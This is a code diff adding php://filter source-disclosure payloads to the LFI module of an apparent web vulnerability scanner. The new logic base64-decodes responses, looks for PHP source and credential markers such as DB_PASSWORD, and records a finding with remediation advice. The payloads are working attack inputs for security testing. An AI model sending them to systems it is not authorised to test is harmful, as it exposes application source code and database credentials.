@@ -51,6 +51,19 @@ class LFIModule(BaseModule):
         (r"; for 16-bit app support", "Windows win.ini")
     ]
 
+    # PHP stream-wrapper source-disclosure — a completely different
+    # technique from path traversal: no filesystem path leaves the
+    # application at all (so "does the value contain ../" style filters
+    # never even see anything to block), yet it reads the CURRENT
+    # application's own PHP source through the include/require sink,
+    # commonly revealing DB credentials and internal logic even when
+    # traversal to /etc/passwd is blocked outright.
+    PHP_FILTER_PAYLOADS = [
+        "php://filter/convert.base64-encode/resource=index",
+        "php://filter/convert.base64-encode/resource=config",
+        "php://filter/convert.base64-encode/resource=../config",
+    ]
+
     def run(self):
         self.ui.section("LFI — Local File Inclusion / Path Traversal Detection")
         if not requests:
@@ -133,6 +146,17 @@ class LFIModule(BaseModule):
                         time.sleep(self.delay)
                     except Exception:
                         continue
+
+                # php://filter source-code disclosure — a DIFFERENT technique
+                # from path traversal above (no filesystem path at all, so
+                # traversal-sequence filters/WAF rules don't apply to it),
+                # only tried once the traversal payloads found nothing for
+                # this param, to keep the common case (traversal already
+                # works) from getting slower.
+                if not found_here and self._test_php_filter(s, endpoint, param, baseline_text):
+                    found += 1
+                    found_here = True
+
                 if found > 10:
                     break
             if found > 10:
@@ -246,4 +270,64 @@ class LFIModule(BaseModule):
                 )
                 self.ui.find("critical", f"LFI via '{param}' ({sig_desc})", url)
                 return True
+        return False
+
+    def _check_php_filter_response(self, body):
+        """Return a decoded snippet if `body` looks like base64-encoded PHP
+        source (the php://filter/convert.base64-encode response shape),
+        else None. Base64 is a tight enough character set that a normal
+        HTML/JSON error page essentially never matches this by coincidence."""
+        stripped = (body or "").strip()
+        if not (20 <= len(stripped) <= 200000):
+            return None
+        if not re.match(r'^[A-Za-z0-9+/=\s]+$', stripped):
+            return None
+        try:
+            import base64
+            padded = stripped + "=" * (-len(stripped) % 4)
+            decoded = base64.b64decode(padded, validate=False)
+            text = decoded.decode('utf-8', errors='ignore')
+        except Exception:
+            return None
+        if any(marker in text for marker in ("<?php", "<?=", "define(", "DB_PASSWORD", "<%")):
+            return text
+        return None
+
+    def _test_php_filter(self, s, endpoint, param, baseline_text) -> bool:
+        baseline_decoded = self._check_php_filter_response(baseline_text)
+        for payload in self.PHP_FILTER_PAYLOADS:
+            url = _qjoin(endpoint, f"{param}={urllib.parse.quote(payload)}")
+            try:
+                resp = s.get(url, timeout=self.timeout)
+            except Exception:
+                continue
+
+            decoded = self._check_php_filter_response(resp.text)
+            time.sleep(self.delay)
+            if not decoded or decoded == baseline_decoded:
+                continue
+
+            self.db.add(
+                title=f"LFI — Source Code Disclosure via php://filter Wrapper ('{param}')",
+                severity="critical", url=endpoint, module=self.NAME,
+                description=(
+                    f"Parameter '{param}' passes through to a PHP include/require sink without "
+                    "restricting the URL scheme. The php://filter wrapper with "
+                    "convert.base64-encode was used to dump this file's own PHP SOURCE CODE "
+                    "(not just traverse to /etc/passwd) — this bypasses any filter that only "
+                    "checks for path-traversal sequences ('../'), since php://filter never "
+                    f"touches a filesystem path at all. Decoded snippet: {decoded[:200]}"
+                ),
+                remediation=(
+                    "Never pass user input to include()/require()/file_get_contents(). If "
+                    "dynamic includes are unavoidable, use a strict allow-list of filenames and "
+                    "explicitly reject any input containing '://' — this blocks every PHP "
+                    "stream wrapper (php://, data://, expect://, zip://, phar://), not just this one."
+                ),
+                cvss="9.1", confidence="CONFIRMED", confidence_score=95,
+                validation_steps=["php_filter_wrapper_accepted", "base64_decoded_to_php_source", "baseline_compared"],
+                evidence=[f"Payload: {payload}", f"Decoded (first 300 chars): {decoded[:300]}"],
+            )
+            self.ui.find("critical", f"LFI — Source disclosure via php://filter ('{param}')", endpoint)
+            return True
         return False
